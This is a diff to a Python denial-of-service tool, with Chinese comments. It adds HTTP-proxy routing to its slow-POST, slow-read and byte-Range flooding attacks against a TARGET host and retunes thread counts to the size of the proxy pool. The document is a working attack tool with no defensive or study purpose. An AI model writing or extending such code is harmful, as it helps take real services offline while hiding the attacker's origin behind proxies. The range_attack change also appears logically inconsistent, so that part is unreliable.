@@ -30,7 +30,7 @@ except Exception:
 
 if not CONC:
     # 代理池有多少，线程就按池的 1/12 放大（至少 512，最多 2048），保证每个代理都被用到
-    CONC = max(512, min(2048, len(PROXIES) // 12 or 512))
+    CONC = max(256, min(800, len(PROXIES) // 30 or 256))
 
 SSL_CTX = ssl.create_default_context()
 SSL_CTX.check_hostname = False
@@ -42,7 +42,10 @@ socks = []
 
 def _close_all(*_):
     stop.set()
-    _flush_pool()
+    try:
+        _flush_pool()
+    except Exception:
+        pass
     for s in socks[:]:
         try:
             s.close()
@@ -239,12 +242,34 @@ def amp_flood():
 
 
 # ---------------- L7 / CC ----------------
+def _proxy_open(port, timeout=4):
+    """通过 HTTP 代理建立到 TARGET:port 的连接（绝对 URI 方式），返回 socket 或 None。"""
+    pr = _next_proxy()
+    if not pr:
+        return None
+    try:
+        ph, pp = pr.rsplit(":", 1)
+        s = socket.socket()
+        s.settimeout(timeout)
+        s.connect((ph, int(pp)))
+        return s
+    except Exception:
+        _mark_dead(pr)
+        return None
+
+
 def slow_post():
     ports = [p for p in PORTS if p in (80, 443, 8000, 8080)] or PORTS
     while not stop.is_set():
         try:
-            s = _connect(random.choice(ports), timeout=4)
-            s.sendall(f"POST / HTTP/1.1\r\nHost: {TARGET}\r\nContent-Type: application/x-www-form-urlencoded\r\n"
+            if PROXIES:
+                s = _proxy_open(random.choice(ports))
+                if not s:
+                    time.sleep(.5); continue
+            else:
+                s = _connect(random.choice(ports), timeout=4)
+            path = f"http://{TARGET}:{random.choice(ports)}/" if PROXIES else "/"
+            s.sendall(f"POST {path} HTTP/1.1\r\nHost: {TARGET}\r\nContent-Type: application/x-www-form-urlencoded\r\n"
                       f"Content-Length: 999999999\r\n\r\n".encode())
             socks.append(s)
             while not stop.is_set():
@@ -278,8 +303,13 @@ def slow_read():
     while not stop.is_set():
         for p in PORTS:
             try:
-                s = _connect(p, timeout=3)
-                s.sendall(f"GET / HTTP/1.1\r\nHost: {TARGET}\r\nConnection: keep-alive\r\n\r\n".encode())
+                if PROXIES:
+                    s = _proxy_open(p, timeout=3)
+                    if not s: continue
+                else:
+                    s = _connect(p, timeout=3)
+                sp = f"http://{TARGET}:{p}/" if PROXIES else "/"
+                s.sendall(f"GET {sp} HTTP/1.1\r\nHost: {TARGET}\r\nConnection: keep-alive\r\n\r\n".encode())
                 socks.append(s)
                 while not stop.is_set():
                     s.recv(1)
@@ -292,6 +322,8 @@ def range_attack():
     while not stop.is_set():
         for p in PORTS:
             rng = ", ".join(f"bytes={i * 1000}-{i * 1000 + 999}" for i in range(20))
+            if _via_proxy(p, "/", "GET", b"", f"Range: {rng}\r\n") or PROXIES:
+                continue
             _http_request(p, "/", "GET", b"", f"Range: {rng}\r\n")
 
 
